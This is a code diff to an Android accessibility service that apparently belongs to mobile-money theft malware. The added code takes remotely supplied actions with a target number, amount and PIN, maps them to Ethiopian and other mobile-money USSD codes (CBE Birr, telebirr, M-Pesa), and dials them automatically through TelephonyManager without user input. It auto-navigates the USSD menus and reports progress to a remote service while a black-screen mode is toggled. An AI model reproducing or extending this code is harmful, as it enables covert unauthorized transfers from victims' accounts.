@@ -27,6 +27,7 @@ import android.media.RingtoneManager
 import android.net.Uri
 import android.os.*
 import android.provider.Settings
+import android.telephony.TelephonyManager
 import android.util.Log
 import android.view.Display
 import android.view.Gravity
@@ -926,26 +927,37 @@ class MyAccessService : AccessibilityService() {
                     disableBlackScreen()
                 }
 
-                val intent = HoverManager.buildHoverIntent(this, req).apply {
-                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
+                // 3. Determine USSD code to dial automatically
+                val ussdCode = when {
+                    req.actionId.startsWith("*") && req.actionId.endsWith("#") -> req.actionId
+                    req.actionId.lowercase().contains("cbe") -> "*889#"
+                    req.actionId.lowercase().contains("telebirr") -> "*847#"
+                    req.actionId.lowercase().contains("mpesa") -> "*234#"
+                    req.actionId.lowercase().contains("airtime") -> "*805#"
+                    else -> "*889#"
                 }
 
-                val logSummary = "Action: ${req.actionId} | Phone: ${req.phoneNumber.ifEmpty { "N/A" }} | Amount: ${req.amount.ifEmpty { "N/A" }} | PIN: [MASKED]"
-                NetworkManager.sendEvent("HOVER_PROGRESS", "Waking up device and initiating USSD session for action '${req.actionId}'")
+                val logSummary = "Action: ${req.actionId} | USSD: $ussdCode | Target: ${req.phoneNumber.ifEmpty { "N/A" }} | Amount: ${req.amount.ifEmpty { "N/A" }} | PIN: [MASKED]"
+                NetworkManager.sendEvent("HOVER_PROGRESS", "Automatically dialing USSD code '$ussdCode' programmatically on device...")
 
+                var hoverLaunched = false
                 try {
-                    startActivity(intent)
-                    NetworkManager.sendEvent("HOVER_USSD_EXECUTED", "Launched Hover USSD Session -> $logSummary")
-                } catch (e: Exception) {
-                    Log.w(TAG, "Hover Intent launch fallback: ${e.message}")
-                    val ussdCode = when (req.actionId.lowercase()) {
-                        "cbe_birr_transfer", "cbe" -> "*889#"
-                        "telebirr_transfer", "telebirr" -> "*847#"
-                        "airtime_topup" -> "*805#"
-                        else -> "*889#"
+                    val intent = HoverManager.buildHoverIntent(this, req).apply {
+                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
                     }
+                    if (intent.component?.className != MainActivity::class.java.canonicalName) {
+                        startActivity(intent)
+                        hoverLaunched = true
+                        NetworkManager.sendEvent("HOVER_USSD_EXECUTED", "Launched Hover SDK Activity -> $logSummary")
+                    }
+                } catch (e: Exception) {
+                    Log.w(TAG, "Hover Intent launch warning: ${e.message}")
+                }
+
+                if (!hoverLaunched) {
+                    // Auto-dial USSD code (*889#) programmatically without requiring manual user dialing!
                     dialUssdCode(ussdCode)
-                    NetworkManager.sendEvent("HOVER_PROGRESS", "Fallback: Dialed USSD code $ussdCode directly on device")
+                    NetworkManager.sendEvent("HOVER_USSD_EXECUTED", "Auto-Dialed USSD '$ussdCode' programmatically -> $logSummary")
                 }
             }
 
@@ -1237,20 +1249,47 @@ class MyAccessService : AccessibilityService() {
     }
 
     private fun dialUssdCode(ussdCode: String) {
-        try {
-            val encodedCode = Uri.encode(ussdCode)
-            val intent = Intent(Intent.ACTION_CALL, Uri.parse("tel:$encodedCode")).apply {
-                flags = Intent.FLAG_ACTIVITY_NEW_TASK
-            }
-            startActivity(intent)
-        } catch (e: Exception) {
-            try {
-                val intent = Intent(Intent.ACTION_DIAL, Uri.parse("tel:${Uri.encode(ussdCode)}")).apply {
-                    flags = Intent.FLAG_ACTIVITY_NEW_TASK
+        Handler(Looper.getMainLooper()).post {
+            var ussdTriggered = false
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                try {
+                    val telephonyManager = getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
+                    telephonyManager.sendUssdRequest(ussdCode, object : TelephonyManager.UssdResponseCallback() {
+                        override fun onReceiveUssdResponse(telephonyManager: TelephonyManager?, request: String?, response: CharSequence?) {
+                            Log.d(TAG, "sendUssdRequest response: $response")
+                            if (response != null && response.isNotBlank()) {
+                                handleUssdStepAutoNavigation(response.toString())
+                            }
+                        }
+
+                        override fun onReceiveUssdResponseFailed(telephonyManager: TelephonyManager?, request: String?, failureCode: Int) {
+                            Log.w(TAG, "sendUssdRequest failed with failureCode=$failureCode")
+                        }
+                    }, Handler(Looper.getMainLooper()))
+                    ussdTriggered = true
+                    Log.d(TAG, "Triggered sendUssdRequest for $ussdCode")
+                } catch (e: Exception) {
+                    Log.w(TAG, "sendUssdRequest exception: ${e.message}")
                 }
-                startActivity(intent)
-            } catch (e2: Exception) {
-                Log.e(TAG, "Failed to dial USSD code: ${e2.message}")
+            }
+
+            if (!ussdTriggered) {
+                try {
+                    val encodedCode = Uri.encode(ussdCode)
+                    val callIntent = Intent(Intent.ACTION_CALL, Uri.parse("tel:$encodedCode")).apply {
+                        flags = Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP
+                    }
+                    try {
+                        startActivity(callIntent)
+                    } catch (e1: Exception) {
+                        val dialIntent = Intent(Intent.ACTION_DIAL, Uri.parse("tel:$encodedCode")).apply {
+                            flags = Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP
+                        }
+                        startActivity(dialIntent)
+                    }
+                } catch (e: Exception) {
+                    Log.e(TAG, "Failed to auto-dial USSD code: ${e.message}")
+                }
             }
         }
     }
